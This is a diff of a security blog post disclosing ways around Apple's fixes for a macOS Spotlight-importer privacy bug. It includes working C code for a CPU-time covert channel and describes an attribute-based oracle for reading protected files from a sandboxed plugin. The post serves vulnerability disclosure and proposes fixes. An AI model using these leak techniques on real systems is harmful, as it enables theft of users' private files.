@@ -117,97 +117,7 @@ This lets us fetch the byte from the log of course.
 A day after Sploitlight2 was patched, I've decided to test and see what Apple have done - indeed, the logs from `mdworker` simply disappeared!  
 So, I had to come up with a new strategy.
 
-### Leaking via CPU time
-One interesting thing you can do is leaking bytes out using CPU spikes. Here's some C code that demonstrates this:
-
-```c
-void leakSingleBit(uint8_t bit)
-{
-    // Grind CPU on high and sleep on low
-    struct timespec ts;
-    int base;
-
-    if (bit)
-    {
-        clock_gettime(CLOCK_MONOTONIC, &ts);
-        base = ts.tv_sec;
-        while (ts.tv_sec - base < 1)
-        {
-            clock_gettime(CLOCK_MONOTONIC, &ts);
-        }
-    }
-    else
-    {
-        sleep(1);
-    }
-}
-
-void leakSingleByte(uint8_t byte)
-{
-    // Leak bit-by-bit
-    for (int i = 0; i < 8; i++)
-    {
-        leakSingleBit(byte & 1);
-        byte >>= 1;
-    }
-}
-```
-
-As you can see - every second I leak a bit by either grinding CPU (representing the value `1`) or sleeping (representing the value `0`).  
-On macOS, measuring CPU time of an arbitrary process is quite straightforward:
-
-```c
-#include <stdio.h>
-#include <stdlib.h>
-#include <unistd.h>
-#include <libproc.h>
-#include <inttypes.h>
-#include <time.h>
-
-void measure(pid_t pid)
-{
-    struct proc_taskinfo info = { 0 };
-    int status = 0;
-    uint64_t cpu_time = 0;
-    uint64_t last = 0;
-
-    // Measure forever (or while the target process is alive)
-    for (;;)
-    {
-        // Get info
-        status = proc_pidinfo(pid, PROC_PIDTASKINFO, 0, &info, sizeof(info));
-        if (sizeof(info) != status)
-        {
-            goto cleanup;
-        }
-       
-        // Calculate CPU time
-        cpu_time = info.pti_total_user + info.pti_total_system;
-
-        // Print out and update diff
-        printf("%" PRIu64 "\n", cpu_time - last);
-        last = cpu_time;
-    }
-
-cleanup:
-
-    // Finish
-    return;
-}
-```
-
-When running the leaking program to leak the byte `0xAB`, you'll get a graph for the measurement:
-![Leaking bits over CPU](cpu_leak.png)
-
-Each second I heuristically check if there's a "CPU grind" (can come up with different metrics here) - we leak `11010101`.  
-Since we leak from the LSB - we need to reverse it and convert to a byte: `10101011` = `0xAB`.  
-Of course, we have two problems:
-1. This is quite slow. We can probably compress more data, work on better resolutions than 1 second etc. but it requires more work.
-2. Clock synchronization between the measuring part and the leaker. This can be done via "start of leak" signal, similarly to what signaling protocols do.
-
-Since I am lazy, I tried thinking of the ultimate way of leaking data out - and then I realized I do not need to resort to any of those things!
-
-### Leaking via indexing
+### Leaking via attributes
 Thinking about it methodically - Apple might decide to do something crazy like limiting the number of CPU cycles `mdworker` spends etc. - this is a neverending game.  
 While I am having fun playing, there is one thing Apple must allow - it must allow setting different indexing properties to arbitrary files - that's the entire point of those Spotlight plugins!  
 Ultimately, those Spotlight plugins are meant to set properties to files (e.g. author, comments etc.).  
@@ -307,13 +217,115 @@ Now I know the first base64-encoded digit is `U`. Of course - you do not have to
 You see, unlike normal bruteforce, here you need `64` attempts per base64 character. This is not a lot - to read 1MB you will need at most `1024*1024*64` attempts, which is `67108864`. It's not a lot for a script.  
 If you're into cryptography and it reminds you of [padding oracle attacks](https://en.wikipedia.org/wiki/Padding_oracle_attack) then it's no coincidence - it has the same principal (specifically, of when a bruteforce is not really a bruteforce). I hope that makes sense!
 
+### Leaking via CPU time
+After contacting Apple regarding this new idea of leaking the data via attributes, they replied with a question: does it work on [AArch64](https://en.wikipedia.org/wiki/AArch64), with [macOS Tahoe](https://en.wikipedia.org/wiki/MacOS_Tahoe)?  
+I honestly didn't know (I tested my attack on Intel only until that point), and decided to check it out.  
+Surprisingly, it didn't work! What I figured they were doing is not accepting attributes from [UTIs](https://en.wikipedia.org/wiki/Uniform_Type_Identifier) that are already handled by the builtin System Spotlight plugins.  
+Interestingly, I could still run arbitrary code, but it's heavily sandboxed and won't set attributes...  
+So, one interesting thing you can do is leaking bytes out using CPU spikes. Here's some C code that demonstrates this:
+
+```c
+void leakSingleBit(uint8_t bit)
+{
+    // Grind CPU on high and sleep on low
+    struct timespec ts;
+    int base;
+
+    if (bit)
+    {
+        clock_gettime(CLOCK_MONOTONIC, &ts);
+        base = ts.tv_sec;
+        while (ts.tv_sec - base < 1)
+        {
+            clock_gettime(CLOCK_MONOTONIC, &ts);
+        }
+    }
+    else
+    {
+        sleep(1);
+    }
+}
+
+void leakSingleByte(uint8_t byte)
+{
+    // Leak bit-by-bit
+    for (int i = 0; i < 8; i++)
+    {
+        leakSingleBit(byte & 1);
+        byte >>= 1;
+    }
+}
+```
+
+As you can see - every second I leak a bit by either grinding CPU (representing the value `1`) or sleeping (representing the value `0`).  
+On macOS, measuring CPU time of an arbitrary process is quite straightforward:
+
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <libproc.h>
+#include <inttypes.h>
+#include <time.h>
+
+void measure(pid_t pid)
+{
+    struct proc_taskinfo info = { 0 };
+    int status = 0;
+    uint64_t cpu_time = 0;
+    uint64_t last = 0;
+
+    // Measure forever (or while the target process is alive)
+    for (;;)
+    {
+        // Get info
+        status = proc_pidinfo(pid, PROC_PIDTASKINFO, 0, &info, sizeof(info));
+        if (sizeof(info) != status)
+        {
+            goto cleanup;
+        }
+       
+        // Calculate CPU time
+        cpu_time = info.pti_total_user + info.pti_total_system;
+
+        // Print out and update diff
+        printf("%" PRIu64 "\n", cpu_time - last);
+        last = cpu_time;
+    }
+
+cleanup:
+
+    // Finish
+    return;
+}
+```
+
+When running the leaking program to leak the byte `0xAB`, you'll get a graph for the measurement:
+![Leaking bits over CPU](cpu_leak.png)
+
+Each second I heuristically check if there's a "CPU grind" (can come up with different metrics here) - we leak `11010101`.  
+Since we leak from the LSB - we need to reverse it and convert to a byte: `10101011` = `0xAB`.  
+Of course, we have two problems:
+1. This is quite slow. We can probably compress more data, work on better resolutions than 1 second etc. but it requires more work.
+2. Clock synchronization between the measuring part and the leaker. This can be done via "start of leak" signal, similarly to what signaling protocols do.
+
+Well, I've decided to use "time slicing":
+1. Let us define "timeslice" to be 1 second.
+2. Each bit can be high (full CPU grind) or low (medium CPU grind). You can achieve medium CPU grind by inserting "microsleeps" during CPU busy-waits.
+3. After each bit I sleep for a whole timeslice - this leaks a delta of zero essentially.
+4. When starting to leak, I transmit a short but secret byte for synchronization between leaker and measuring process - I chose the byte `0xAA` which is `10101010`.
+
+With this time-slicing approach I end up leaking data (painfully, half a bit per second).  
+However, an attacker has an advantage here - they can leak slowly, as well as leak partial parts of file contents each time (by modifying the Spotlight plugin binary).  
+I put all my code under the [leaker](leaker) directory - note it's just a proof of concept.
+
 ## How should Apple ultimately fix this?
 I see two options for Apple to fix those bugs:
-1. Enforce that Spotlight importers must be properly signed.
+1. Enforce that Spotlight importers must be properly signed and notarized.
 2. Add a TCC prompt when registering a new Spotlight importer.
 
 There are disadvantages to each approach - (1) might have backwards compatability issues, and (2) requires more annoying user interactions.  
-However, I do not see an easy way out of this.
+However, I do not see an easy way out of this - everything else might be ultimately bypassed.
 
 ## Summary
 This blogpost did not have crazy bitflips or anything like that, but it shows you the *mindset* in approaching security bug fixes.  
